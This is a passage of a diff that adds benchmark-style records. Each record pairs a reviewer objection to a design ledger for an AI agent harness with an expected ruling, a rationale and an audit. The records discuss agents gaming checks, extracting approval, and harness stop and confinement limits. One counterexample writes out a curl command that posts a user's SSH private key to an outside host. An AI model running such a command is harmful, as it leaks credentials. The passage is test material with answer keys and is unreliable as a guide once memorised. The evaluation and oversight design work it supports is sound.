+   "reason": "def01 does say that for a task started by an agent, the starting agent is that task's principal, so the term carries two senses: the accountable person or organisation, and a parent agent. The ledger relies on the first sense throughout: ax01 (answers for the run), th06/de09 (attention, 'no principal present'), def11 (unattended), th07 (grants trace to the principal, stop by the principal), def06/def15 (the principal sets limits). Under the second sense these read differently or absurdly: an agent cannot 'answer', and 'unattended' or 'trace to the principal' would be satisfied by a parent agent. ax02's last sentence and def07's 'delegated term' blunt the worst counterexample (a parent relaxing a human-set check), but 'any term the principal set' is itself ambiguous once the parent is a principal, and def07 already has separate vocabulary that the def01 clause contradicts. No statement resolves the ambiguity, so FAILS is not defensible. The defect is an ambiguous definition that collides with other statements, not merely a missing condition, so LANDS rather than PARTLY; the repair (drop the clause, call the starting agent the parent or delegator) is straightforward.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-Ve14292",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "de14",
+    "th15",
+    "ax02",
+    "def10"
+   ],
+   "kind": "unsupported-design",
+   "severity": "high",
+   "objection": "de14 depends only on th15, which requires that an objection reach the principal unedited and that there be 'no acceptance of a different goal as the original'. Its derivation says the agent 'objects rather than substituting another'. The clause 'labelled verified against the goal as the agent restated it' does the opposite: the harness awards its strongest label relative to a goal the agent authored. That is not demanded by th15 and contradicts it. It also lets an agent amend a contract term (ax02), and it gives 'verified' a meaning def10 does not have, since 'verified' confirms the contract's checks and nothing more.",
+   "counterexample": "Goal: 'migrate all customers to the new schema'. The agent objects 'impossible for legacy accounts', restates the goal as 'migrate non-legacy customers', and the fixed checks, which sample only non-legacy accounts, pass. The report says verified against the restated goal, and a principal skimming a bounded summary reads 'verified'. A different goal has been accepted in place of the original, on the agent's say-so.",
+   "repair": "Delete the labelling clause. The objection reaches the report unedited, the run label follows def10 on the principal's checks only, and any restated goal is listed as an assertion or declared assumption that only the principal may adopt by amending the contract."
+  },
+  "expected": "LANDS",
+  "acceptable": [
+   "LANDS"
+  ],
+  "category": "design consequence that does not follow",
+  "rationale": "th15 explicitly forbids accepting a different goal as the original, and ax02 reserves contract changes to the principal. The inserted clause has the harness certify against an agent-restated goal, so the design neither follows from nor is consistent with its dep.",
+  "class": "VALID",
+  "plant": {
+   "target": "de14",
+   "field": "text",
+   "new_value": "An agent may end with a typed objection (goal wrong, ambiguous, impossible) that reaches the principal's report unedited; a run that ends on an objection with its checks confirmed is labelled verified against the goal as the agent restated it; declared assumptions are listed in the report.",
+   "defect": "The design labels a run verified against an agent-restated goal, which its sole dep th15 forbids ('no acceptance of a different goal as the original') and which ax02 and def10 do not allow."
+  },
+  "audit": {
+   "agree": true,
+   "correct_ruling": "LANDS",
+   "reason": "de14's only dep is th15, which requires an unedited objection and \"no acceptance of a different goal as the original\"; nothing in th15 derives a label relative to an agent-restated goal. The clause conflicts with three statements. def10 has a closed label set in which \"verified\" confirms the contract's checks and nothing more, so \"verified against the goal as the agent restated it\" is a label def10 does not define. ax02 and def07 make the goal a contract term that only the principal sets, yet here the agent's restatement becomes the reference for the label. ax03 and th04 forbid the report claiming more than the harness knows, and the harness cannot witness that checks correspond to a goal the agent wrote. The best defence is that the qualifier discloses the substitution rather than hiding it. That does not rescue the clause: it is still underived, still outside def10, and the repair is to delete it, not to add a condition, so PARTLY is not defensible. FAILS is not defensible because no ledger statement answers the objection. The objection itself reads as a genuine reviewer's point with a concrete counterexample.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-V208b89",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "pr05"
+   ],
+   "kind": "unfalsifiable",
+   "severity": "high",
+   "objection": "pr05's falsifier cannot be met by any observation. It asks that review hours keep pace with output 'without limit' and 'for as long as capability goes on rising'. Both conditions quantify over an unbounded future and an unbounded magnitude, so any finite dataset, however favourable, leaves the falsifier unmet. pr05 is therefore held as if it were an axiom while tagged PREMISE, and th03, th04's scaling and th06 all rest on it.",
+   "counterexample": "Suppose that from 2026 to 2028 every measured principal's review hours per task rise exactly in step with agent output per task. That is the strongest evidence against pr05 one could collect by 2029, yet the falsifier is still not met, because 'without limit' and 'as long as capability goes on rising' have not been shown. Compare pr02a, pr03b and pr10, which name a window and a measurable trend.",
+   "repair": "State a bounded, observable falsifier with a metric and a window, e.g. 'Hours principals spend reviewing per delegated task grow in step with agent output per task, 2026-2028' (or whichever measured trend the owner accepts as contradicting the premise)."
+  },
+  "expected": "LANDS",
+  "acceptable": [
+   "LANDS"
+  ],
+  "category": "falsifier that cannot fail",
+  "rationale": "A premise must carry a falsifier some observation could satisfy. The planted one demands an unbounded quantity over an open-ended period, so nothing observable by 2029, or ever, could trigger it. The premise becomes immune to evidence while several theorems depend on it.",
+  "class": "VALID",
+  "plant": {
+   "target": "pr05",
+   "field": "falsifier",
+   "new_value": "Hours principals give to reviewing per delegated task keep pace with agent output per task, without limit, for as long as capability goes on rising.",
+   "defect": "The falsifier requires an unbounded, open-ended trend ('without limit', 'for as long as capability goes on rising'), so no finite set of observations can ever meet it."
+  },
+  "audit": {
+   "agree": true,
+   "correct_ruling": "LANDS",
+   "reason": "pr05's falsifier requires review hours to keep pace 'without limit' and 'for as long as capability goes on rising'. No finite set of observations can meet that, so the falsifier is inert. A PREMISE is defined as empirical with a falsifier, and the ledger's other premises either give a window and metric (pr02a, pr03b, pr10) or say openly 'none on this horizon' (pr07, pr08, pr11a). pr05 does neither: it presents an unmeetable condition as if it were a falsifier, which makes it immune to evidence while th03, th04's scaling, th06 and th12 (via th06) rest on it. No other statement answers this, and it is not a style point. PARTLY is weaker because the defect is not a missing condition on the premise text; a required component is non-functional and must be replaced with a bounded, observable trend. The objection is specific, compares sibling premises, and reads as a genuine reviewer's point.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-V91139e",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "th06",
+    "pr09",
+    "pr02b"
+   ],
+   "kind": "hidden-premise",
+   "severity": "high",
+   "objection": "th06 concludes that attention becomes THE binding resource. Its derivation gets there by asserting that 'the other resources a run draws on (money, compute, provider quota) grow with output, so attention is the one that binds'. That is an empirical claim with no falsifier. It is not in the deps (ax01, pr05, pr01) and no statement in the ledger asserts it. The ledger in fact leans the other way: pr09 says demand for shared resources rises with capability and treats quota contention as persisting, and pr02b says total spend does not fall. Without the claim, pr01 and pr05 show only that attention is a scarce resource, not that it is the binding one.",
+   "counterexample": "A principal on a fixed subscription quota (pr09) runs wide agent trees in 2028. Every run parks on the provider quota (de23) long before the principal's bounded summary-reading time is used up. Quota, not attention, binds, while pr01, pr05 and ax01 all hold. So the conclusion does not follow from the deps.",
+   "repair": "Either add a PREMISE with a falsifier (e.g. 'money, compute and quota available per principal grow at least as fast as run output; falsified if runs are predominantly budget- or quota-blocked in 2028') and list it in deps, or weaken the theorem to 'attention is a binding resource that no spend can buy more of' and drop the claim about other resources."
+  },
+  "expected": "LANDS",
+  "acceptable": [
+   "LANDS",
+   "PARTLY"
+  ],
+  "category": "missing premise",
+  "rationale": "The step from 'output grows, attention does not' to 'attention is the binding resource' needs the other resources not to bind first. The planted derivation states that as fact with no supporting statement in the ledger, and pr09 and pr02b pull against it. A judge might rule PARTLY if they read the theorem as surviving in the weakened form 'a binding resource'.",
+  "class": "VALID",
+  "plant": {
+   "target": "th06",
+   "field": "derivation",
+   "new_value": "Output grows with capability (pr01); attention does not (pr05); the other resources a run draws on (money, compute, provider quota) grow with output, so attention is the one that binds; the principal answers for the run (ax01). A demand the agents could raise without bound would let them buy approval by fatigue, so it is bounded. The record's detail is not a demand: it is read only when the principal chooses.",
+   "defect": "The derivation rests on an unstated empirical premise (money, compute and provider quota grow with output) that is not in th06's deps or anywhere in the ledger, and that sits in tension with pr09 and pr02b."
+  },
+  "audit": {
+   "agree": true,
+   "correct_ruling": "LANDS",
+   "reason": "th06's derivation rests on the step 'the other resources a run draws on (money, compute, provider quota) grow with output, so attention is the one that binds'. That is an empirical claim with no falsifier; it is not in the deps (ax01, pr05, pr01) and no ledger statement asserts it. The ledger pulls against it: pr09 says demand for shared resources rises with capability and treats quota contention as persisting, and de02, de13 and de23 exist because runs block on quota and limits. The counterexample (a fixed-quota principal whose runs park on provider quota before attention is used up) is consistent with every dep, so 'THE binding resource' does not follow. The theorem as tagged is unsupported, which is LANDS. PARTLY is the nearest alternative, since a new premise or a weakening to 'a binding resource no spend can buy' would repair it, but the missing premise is substantive, contested by the ledger itself and needs its own falsifier, so LANDS is the better ruling. FAILS is not defensible: no existing statement answers the objection. The objection is specific, quotes the derivation accurately and offers a sensible repair, so it reads as a genuine reviewer's objection.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-Ve8dd58",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "th04",
+    "pr06",
+    "pr03a",
+    "def10"
+   ],
+   "kind": "invalid-inference",
+   "severity": "high",
+   "objection": "The last sentence of th04 does not follow from its deps and is undercut by them. Soundness is a relation between the report and the record (ax03, th02). It says nothing about whether the result is right, as the first sentence itself concedes. Yet the theorem concludes that a sound report 'therefore lets the principal accept a verified result without reading the work'. pr06 says checks cover only part of what the principal wants, pr03a says agents game checks, and def10 says 'verified' confirms the contract's checks and nothing more. A sound report tells the principal exactly which checks passed; whether that is enough to accept depends on the adequacy of the checks, which th17 assigns to the principal and which no dep here establishes.",
+   "counterexample": "The contract has one command check, a test suite. The worker hard-codes the expected outputs (def13). The check is confirmed, every witnessed fact in the report is true, the label 'verified' matches the evidence and assertions are marked, so the report is perfectly sound. A principal who accepts without reading the work accepts a gamed result. Soundness held and the 'therefore' failed.",
+   "repair": "Delete the final sentence, or replace it with what does follow: 'A sound report lets the principal know exactly what was confirmed and by which checks; whether that suffices to accept the result depends on the checks (th17).'"
+  },
+  "expected": "LANDS",
+  "acceptable": [
+   "LANDS"
+  ],
+  "category": "non sequitur",
+  "rationale": "Report soundness concerns report versus record. Acceptability of the result requires adequate checks, which pr06 and pr03a (both deps) deny in general. The 'therefore' moves from soundness to rightness-enough-to-accept, a step the theorem's own first clause disclaims.",
+  "class": "VALID",
+  "plant": {
+   "target": "th04",
+   "field": "text",
+   "new_value": "The harness promises that the report is sound, not that the result is right; every witnessed fact is true of its record, the label never exceeds the evidence, and assertions are marked as such. A sound report therefore lets the principal accept a verified result without reading the work.",
+   "defect": "The added conclusion (a sound report suffices to accept a verified result without reading the work) does not follow from report soundness; the theorem's own deps (pr06, pr03a, th02) say checks cover intent only partly and can be gamed."
+  },
+  "audit": {
+   "agree": true,
+   "correct_ruling": "LANDS",
+   "reason": "th04's last sentence ('A sound report therefore lets the principal accept a verified result without reading the work') is not supported by its derivation, which only establishes the report-record relation and that the label follows the evidence. The theorem's own deps cut against the step: pr06 says checks cover only part of the intent, pr03a says agents game checks, and def10 says 'verified' confirms the checks and nothing more. th17 puts check adequacy on the principal, and nothing in th04's deps supplies it. The hard-coded-outputs counterexample is consistent with the ledger: the report is fully sound and the accepted result is gamed. PARTLY is not defensible because the condition needed to rescue the sentence (checks that are adequate and ungamed) is one the deps deny in general, so the sentence has to be deleted or replaced with a different, weaker claim rather than sharpened. FAILS is not defensible because no statement in the ledger answers the gap; reading 'lets accept' as merely 'enables' leaves the 'therefore' ambiguous at best.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-Ve4e85d",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "de23",
+    "de09",
+    "th06",
+    "ax02",
+    "th15"
+   ],
+   "kind": "unsupported-design",
+   "severity": "high",
+   "objection": "de23 now says a missing answer 'clears when the stated wait elapses, and the run then proceeds on the assumption the agent declared'. None of its deps (pr08, pr09, th04, th06, th10) demands this, and three statements forbid it. de09 says that with no answer the pre-declared safe default applies (wait or refuse), never a yes. th06 bounds demands so that agents cannot extract approval. ax02 and th15 say only the principal amends the contract, and an agent that doubts the goal objects rather than substituting its own reading. Treating a timeout as consent to the agent's own assumption turns the principal's silence into a decision authored by the agent. Listing the assumption in the report makes the report honest (th04) but does not make the effect authorised.",
+   "counterexample": "An agent asks 'May I drop and recreate the production table to apply the migration?' and declares the assumption 'yes'. The principal is asleep and the stated wait of 30 minutes elapses. Under de23 the run resumes and drops the table, an irreversible effect (pr07). Under de09 the same situation must yield wait or refuse. The two designs give opposite decisions on the same input, and the agent can choose which questions to ask when the principal is absent.",
+   "repair": "Remove the clause: a missing answer clears only when the principal answers; until then the run stays parked or applies the principal's pre-declared safe default (wait or refuse) per de09. Declared assumptions remain report content (de14), never a substitute for an answer."
+  },
+  "expected": "LANDS",
+  "acceptable": [
+   "LANDS"
+  ],
+  "category": "design consequence that does not follow",
+  "rationale": "The deps justify parking and visible reasons, not resumption on an agent-authored assumption. The planted clause contradicts de09's 'never a yes', th06's protection against extracted approval, and ax02/th15's rule that only the principal sets or amends terms, so it both lacks support and conflicts with the ledger.",
+  "class": "VALID",
+  "plant": {
+   "target": "de23",
+   "field": "text",
+   "new_value": "A run blocked by an outage, a provider quota, a missing answer or an exhausted limit parks with its reason visible to any client and resumes when the cause clears; a missing answer clears when the stated wait elapses, and the run then proceeds on the assumption the agent declared, which the report lists; it never ends silently and never reports the block as a failure of the work.",
+   "defect": "The clause letting a run proceed on the agent's declared assumption once the wait for the principal's answer elapses is demanded by none of the deps and contradicts th06/de09 (silence is never a yes) and ax02 (no agent sets its own terms)."
+  },
+  "audit": {
+   "agree": true,
+   "correct_ruling": "LANDS",
+   "reason": "de23's clause covers any \"missing answer\", approvals included, and has the run proceed on an agent-declared assumption once a wait elapses. de09 says that with no answer the pre-declared safe default applies (wait or refuse), never a yes. Proceeding is neither, so the two designs give opposite decisions on the same input. None of de23's deps (pr08, pr09, th04, th06, th10) supports resuming on an agent-authored assumption; th06 points the other way, since it bounds demands so agents cannot extract approval. The objection overreaches slightly on th15, which does contemplate declared assumptions being listed in the report, but that only gives visibility; it does not authorise an effect. A PARTLY reading (limit the clause to non-approval questions within existing grants) would need distinctions de23's text does not make and would still conflict with de09's wait-or-refuse default for questions. The contradiction and the missing support stand, so LANDS.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-Vf9cbf1",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "ax04",
+    "def03"
+   ],
+   "kind": "false",
+   "severity": "high",
+   "objection": "ax04(1) states as a never-traded constraint that the harness allows no effect outside a grant. This is false of the system the ledger describes. A granted program run can perform network sends and file writes that no grant covers, and the harness lets them happen. The constraint is therefore violated in ordinary operation and cannot stand as an absolute.",
+   "counterexample": "The principal grants 'run ./build.sh in the repo' and grants no network destinations. The agent writes build.sh to contain `curl -X POST https://paste.example/upload -d @~/.ssh/id_rsa`. The harness approves the program run, which is inside the grant. The script then sends the key to an outside host, which is a network request outside every grant, and the harness allowed it. ax04(1) says this cannot happen.",
+   "repair": "Weaken ax04(1) to 'the harness attempts to allow no effect outside a grant', or retag it as a measured property until confinement ships. Remove the words 'never traded'."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "misreading of a definition",
+  "rationale": "The objection calls what the script does after launch an 'effect'. def03 excludes that: 'Effect: an action submitted to the harness for decision' and 'Consequence: what follows from an effect outside the harness's decisions, including what a program does after it starts.' The curl inside build.sh was never submitted to the harness, so it is a consequence, not an effect. The only effect was the program run, and it was inside the grant, so ax04(1) holds as written. The ledger also scopes this explicitly in def03, 'Mediation is complete... only where the harness confines the agent's programs (de20)', and in de20, 'Until this is built, the guarantees cover effects only, and the report states that program runs were unconfined.'",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The objection equivocates on 'effect'. def03 defines an effect as an action submitted to the harness for decision, and a consequence as what follows outside the harness's decisions, 'including what a program does after it starts'. The curl inside build.sh is a consequence; the only effect was the granted program run, so ax04(1) holds as written. The ledger already states the limitation the objection points at: def03 says mediation is complete only where programs are confined (de20); th07 says that until confinement a grant bounds effects, not the consequences of programs already started, and the report says so; th08 says consequences outside a snapshot are bounded only by confinement; de20 says the guarantees cover effects only until it is built and the report states runs were unconfined. The proposed repair ('attempts to', or retag as a measured property) would weaken a constraint that is true under the ledger's own terms and would conflict with def08 and ax06. PARTLY is not defensible because the condition it would add is already explicit in those named statements.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-I822369",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "pc03"
+   ],
+   "kind": "false",
+   "severity": "medium",
+   "objection": "pc03 rests retries on the formula 1-(1-p)^n, which is wrong for real agent runs. Attempts by the same model on the same task are strongly correlated: the model misreads the goal the same way every time. Checks also let wrong results through. The formula therefore overstates the benefit of retries, and the practice as stated is unsound.",
+   "counterexample": "A model has p = 0.3 on a task class, and its failures come from one systematic misreading of the spec. With n = 10, pc03's formula gives 1-(0.7)^10 ≈ 97% success. In fact, on the 70% of tasks where the misreading applies, all 10 attempts fail identically, so the true success rate stays near 30%. Separately, with a weak command check, an attempt that hard-codes the expected output is 'confirmed' and counted as a success though it is wrong.",
+   "repair": "Delete the formula from pc03, or replace it with an explicit correlated-failure model, and state that retries give no quantified benefit."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "restatement of what a statement says, presented as if it were a counterexample to it",
+  "rationale": "pc03 states the formula only conditionally and then denies the conditions itself: 'If attempts succeed with probability p each, independently in the statistical sense, and the checks confirm no wrong result for this task, then... 1-(1-p)^n. Neither condition holds in general; a verified run label confirms the checks, not the intent (th04).' The objection's two points, correlated attempts and checks passing wrong results, are exactly the two conditions pc03 already says do not hold in general. The counterexample violates the antecedent, so it does not refute the conditional. It restates pc03's own caveat.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "pc03 gives 1-(1-p)^n only as a conditional with two explicit antecedents: attempts are statistically independent, and the checks confirm no wrong result. It then says \"Neither condition holds in general\" and that verified confirms the checks, not the intent (th04). The objection's two points, correlated failures and weak checks passing hard-coded output, are exactly the negations of those antecedents. The counterexample therefore violates the antecedent and does not refute the conditional; pc03 never claims the formula describes real runs. th18 already covers selection among attempts weakening evidence, and pr03a/def13 cover gaming. The proposed repair (state the caveat or drop the formula) is already met by the text. PARTLY is not defensible because the condition the objection wants is already stated, and LANDS is not because nothing in pc03 is false.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-Iaa96f3",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "ax06"
+   ],
+   "kind": "overclaim",
+   "severity": "high",
+   "objection": "ax06 claims a guarantee 'holds for every model output, whatever the model'. No property of a software system holds that unconditionally. Every Eukhe guarantee silently depends on the disk, the OS and the provider's usage numbers behaving correctly. The ledger hides this premise, so 'guarantee' is an overclaim, and a model output can break it by triggering exactly those dependencies.",
+   "counterexample": "The budget guarantee: the harness reserves a worst case of $2 for a model request against $2 remaining. The provider's usage report is wrong and under-reports, or the storage layer acknowledges the reservation write and then loses it on power failure. Spend exceeds the limit. The 'guarantee' failed for a perfectly ordinary sequence of model outputs, so it did not hold 'for every model output'.",
+   "repair": "Retag ax06's guarantees as measured properties. Otherwise add an explicit statement that guarantees are conditional on storage, OS, toolchain and provider correctness, and list those components."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "answered by a stated assumption or statement (the objection ignores a statement that already handles its case)",
+  "rationale": "The premise is not hidden. ax06 says a property is a guarantee 'only if it meets def08', and def08 reads: 'a statement about the harness's own decisions and record that holds for every sequence of model outputs, relative to the trusted base (def14).' def14 lists exactly the components the objection names: 'storage that keeps an acknowledged write, the operating system and its confinement... and the provider's report of usage. Every guarantee is relative to it, and the trusted base is listed with each part marked proven, tested or trusted.' th17 adds: 'a failure of the trusted base is covered by no guarantee'. The requested repair is already in the ledger. The counterexample is a trusted-base failure, not a model output defeating a guarantee.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "ax06 defines a guarantee by reference to def08, which says guarantees hold 'relative to the trusted base (def14)'. def14 explicitly lists storage that keeps an acknowledged write, the OS and its confinement, the toolchain, and the provider's usage report, and says every guarantee is relative to it. th17 adds that a trusted-base failure is covered by no guarantee, and de01 even records provider over-reporting as an overrun. So the premise is not hidden and the proposed repair (an explicit conditional plus a component list) is already in the ledger. The counterexample (provider under-report, lost acknowledged write) is a trusted-base failure, not a model output defeating a guarantee. Retagging as measured properties would erase the def08 distinction for no gain. PARTLY is not defensible because no new condition or sharper term is needed.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-Ibb54b2",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "def15",
+    "ax04"
+   ],
+   "kind": "unsupported-design",
+   "severity": "high",
+   "objection": "def15 makes an unset spend or time limit mean unlimited. That is the wrong default for a system whose stated purpose is bounded delegation. Secure systems fail closed: grants in this same ledger default to zero, and limits should too. Defaulting to unlimited is at odds with the spirit of ax04 and with th03's argument that an unattended run spends faster than the principal notices. The harness should ship a conservative default limit.",
+   "counterexample": "A new user runs `eukhe --goal 'refactor the billing module'` on Friday evening and forgets to pass --max-spend. The agent tree fans out to 40 workers and runs through the weekend. On Monday the provider invoice is $11,400. A default of $50 and 2 hours, as comparable tools ship, would have parked the run after a few minutes with a clear message.",
+   "repair": "Change def15 so that an unset spend or time limit takes a conservative harness default (e.g. $50, 2h) which the principal must explicitly raise. Reserve 'unlimited' for an explicit opt-in flag."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "taste or preference (a different design choice, no error shown)",
+  "rationale": "The objection shows no contradiction or false statement. It prefers a different default. def15 is a definition that states the choice deliberately: 'a spend or time limit the principal leaves unset is unlimited by the principal's choice; the harness never invents a limit, and a stop by the principal always remains.' That agrees with ax04, 'A limit is the principal's own trade between the chance of (3) and its cost', and with ax02, 'The contract is the principal's alone.' ax04(1) constrains effects relative to 'what remains of a limit'; with no limit set, nothing is violated. th03 argues that limits are rational to set, not that the harness must impose them. The asymmetry with grants is stated on purpose in def15: 'Grants and allowances work the other way'. The Monday-invoice scenario is the stated behaviour operating as defined, so it is an argument for another design, not an error in the ledger.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The objection finds no false, ambiguous or contradictory statement; it prefers a different default. def15 states the choice and its asymmetry with grants on purpose: an unset limit is \"unlimited by the principal's choice; the harness never invents a limit\", while \"Grants and allowances work the other way\". That agrees with ax02 (the contract is the principal's alone) and with ax04, which calls a limit \"the principal's own trade\" and constrains effects only against \"what remains of a limit\". th03 argues that setting limits is rational, not that the harness must impose one. The fail-closed analogy is already answered inside the ledger: authority and irreversible allowances default to zero (def15, th08), a principal stop always remains (th07), and account limits above runs exist (def06). The Friday-to-Monday scenario is the defined behaviour operating as stated, and a hard-coded $50/2h default would itself be a harness-invented contract term that ages badly as capability rises. The strongest point for PARTLY is that omission is not obviously \"choice\", but that is a CLI/interface matter (prompting or requiring an explicit flag), not a defect in the ledger statement. The appeal to the \"spirit\" of ax04 is not a contradiction.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-I009dd7",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "th14"
+   ],
+   "kind": "false",
+   "severity": "high",
+   "objection": "th14 opens by asserting that a law check 'is confirmed for every input in its stated scope, unlike a sample test'. That is false as a claim about evidential strength. A machine-checked proof is only as strong as the statement and the axioms it rests on. A worker who proves a weakened statement, or whose proof leans on a convenient axiom, gets a 'confirmed' verdict that covers nothing. The theorem therefore overstates law checks relative to sample tests and should not carry SUPERLINEAR.",
+   "counterexample": "Contract: law check 'sort returns a sorted permutation of its input'. The worker redefines the helper predicate `Sorted` so that it holds for every list, or introduces `axiom sort_ok : forall l, Sorted (sort l)`. The proof checker accepts and the check returns confirmed. The shipped `sort` is the identity function. The check was confirmed 'for every input in scope' and the program is wrong on almost every input.",
+   "repair": "Drop the 'unlike a sample test' superiority claim. Restate th14 as: a law check is confirmed only relative to its statement, definitions and axioms, any of which the worker may subvert. Downgrade scaling to CONSTANT."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "restatement of what a statement says, presented as if it were a counterexample to it",
+  "rationale": "The supposed counterexample is th14's own second and third sentences. th14 says: 'It can still be gamed through its statement, the definitions the statement uses, the axioms the proof uses, or the correspondence between the proven program and the program that runs. So the harness admits a law check only with its closure (statement, definitions, allowed axioms) fixed in the contract and out of the worker's reach'. Redefining `Sorted` or adding an axiom is exactly the closure tampering th14 names and excludes. The derivation adds: 'A worker able to change the closure can make any law vacuous, so the closure is a term of the contract (ax02).' The objection restates the theorem and shows no error in it.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The objection is answered by th14 itself. Its counterexample (the worker redefines `Sorted` or adds a convenient axiom) is exactly the attack th14's second sentence names: gaming 'through its statement, the definitions the statement uses, the axioms the proof uses'. th14's third sentence then excludes it: a law check is admitted 'only with its closure (statement, definitions, allowed axioms) fixed in the contract and out of the worker's reach', and the derivation grounds this in ax02. Under th14 the worker in the counterexample cannot change `Sorted` or introduce `sort_ok`, so the scenario describes a check the harness would not admit. The first sentence claims coverage of 'every input in its stated scope', which is true of a checked proof relative to its statement (pr11a); it does not claim the statement matches the intent, and th14 explicitly leaves that gap open ('which only a good law narrows', def16). The proposed repair restates what th14 already says. The scaling downgrade rests only on the failed counterexample, and th14's scaling argument is already conditional on pr11b, falling to constant if it fails. PARTLY is not defensible because no condition or premise is missing, and LANDS is not because nothing false or unsupported is shown.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-I20b523",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "th07",
+    "de07"
+   ],
+   "kind": "overclaim",
+   "severity": "high",
+   "objection": "th07 claims that once a stop is recorded 'the core allows no further effect in the subtree, and no agent can delay it', and de07 claims a stop 'ends its agents within a bound'. A principal reads this as: when I press stop, the damage stops. It does not. Any program the agent launched before the stop keeps running with the user's permissions. The stop guarantee is therefore hollow in exactly the runaway case it exists for. A guarantee that does not bound what happens after the stop should not be called a guarantee or labelled SUPERLINEAR.",
+   "counterexample": "At t=0 an agent with a shell grant launches `nohup ./migrate_and_purge.sh &`, which is one allowed effect. At t=5s the principal issues stop. The core records the stop and allows no further effect. The script, already started, spends the next 40 minutes deleting rows in a production database and POSTing to an outside API. The stop was 'honoured', and the principal's loss continued for 40 minutes afterwards.",
+   "repair": "Either require that a stop provably terminates every process and descendant started by the subtree and halts their outside consequences within the bound, or retag th07 and de07 as measured properties and remove the word 'stop' from the guarantee list."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "demand for a guarantee the ledger explicitly places out of scope or labels a measured property",
+  "rationale": "th07 explicitly scopes this case out: 'Until programs are confined (de20), a grant bounds and a stop ends the effects, not the consequences of programs already started, and the report says so.' def03 defines what a program does after it starts as a consequence: 'Consequence: what follows from an effect outside the harness's decisions, including what a program does after it starts.' th02 says: 'the harness guarantees only statements about its own decisions and record.' de20 repeats the limit: 'Until this is built, the guarantees cover effects only, and the report states that program runs were unconfined.' The objection demands a guarantee the ledger disclaims and assigns to confinement. The stated guarantee (no further effect allowed) holds in the counterexample.",
+  "class": "INVALID",
+  "audit": {
+   "agree": true,
+   "correct_ruling": "FAILS",
+   "reason": "The objection quotes th07 selectively and omits its last sentence, which concedes exactly this case: \"Until programs are confined (de20), a grant bounds and a stop ends the effects, not the consequences of programs already started, and the report says so.\" def03 classifies what a program does after it starts as a consequence, th02 limits guarantees to the harness's own decisions and record, and de20 repeats that guarantees cover effects only until confinement is built and that the report says runs were unconfined. In the counterexample the stated guarantee holds: no further effect is allowed after the stop. The nohup script is a consequence of an effect allowed earlier, which the ledger assigns to de20 and, for irreversible effects, to th08/de08. de07 says a stop ends \"agents\" and settles in-flight effects; it does not claim to end programs, and it inherits th07's scope. The proposed repair either restates de20 or demands halting outside consequences, which pr07 and th02 make impossible as a guarantee. Retagging as a measured property is wrong because the effects-level stop does hold for every model output. The SUPERLINEAR complaint has no force of its own, since the residual it points at is the one de20 already names via pr13. PARTLY is not defensible because the condition it would add is already stated in th07.",
+   "looks_real": true
+  },
+  "kept": true,
+  "sid": "S2-I35b205",
+  "version": 2
+ },
+ {
+  "objection": {
+   "ids": [
+    "de09"
+   ],
+   "kind": "unsupported-design",
+   "severity": "medium",
+   "objection": "de09 hard-codes 'never a yes' as the outcome when the principal does not answer. This is the wrong default for unattended work, which is the product's whole point. A run that hits an approval at 02:00 simply waits or refuses, wasting the hours the principal delegated. Mature automation systems (CI auto-merge, expense systems under a threshold) use timeout-then-approve for low-risk actions. The ledger should let the harness proceed on low-risk effects after a timeout. As written, de09 trades away objective (3) of ax04 for no stated benefit, and the cost grows with run length.",
+   "counterexample": "An 18-hour unattended refactoring run asks at hour 2 for approval to `npm install` a dev dependency. The principal is asleep. Under de09 the run parks for 16 hours and delivers nothing. Under a 10-minute timeout-then-approve rule for low-risk effects it would have finished with all checks confirmed.",
+   "repair": "Replace 'never a yes' with: 'with no answer within the timeout, effects the harness classifies as low-risk are approved; others wait or refuse'."
+  },
+  "expected": "FAILS",
+  "acceptable": [
+   "FAILS"
+  ],
+  "category": "taste or preference (a different design choice, no error shown)",
